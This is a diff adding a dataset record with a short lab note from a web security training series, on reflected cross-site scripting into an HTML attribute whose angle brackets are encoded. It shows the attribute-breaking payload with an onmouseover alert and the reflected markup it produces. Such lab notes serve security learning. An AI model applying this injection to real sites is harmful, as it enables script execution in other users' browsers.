@@ -1,0 +1,27 @@
+id: wsa/xss/lab-07/notes.txt
+title: Notes
+category: Payloads
+tool: null
+vuln_class: Xss
+tags:
+- wsa
+- xss
+source_repo: Web-Security-Academy-Series
+source_path: xss/lab-07/notes.txt
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/xss/lab-07/notes.txt
+source_license: GPL-3.0-or-later
+upstream_hash: 623a375e4b3435c166905da4f79f80669e14df39bf17ad19f9a713f72c1d1ccb
+ingest_hash: 13995115860f3df27fd6b7f773b5b0340cf947bcddee8afc7f73e64485505dfb
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  Lab #7 - Reflected XSS into attribute with angle brackets HTML-encoded
+
+  Target Goal - Exploit reflected XSS vulnerability to call the alert function
+
+  Analysis:
+
+  name=search value="" onmouseover="alert(1)">
+
+  " onmouseover="alert(1)
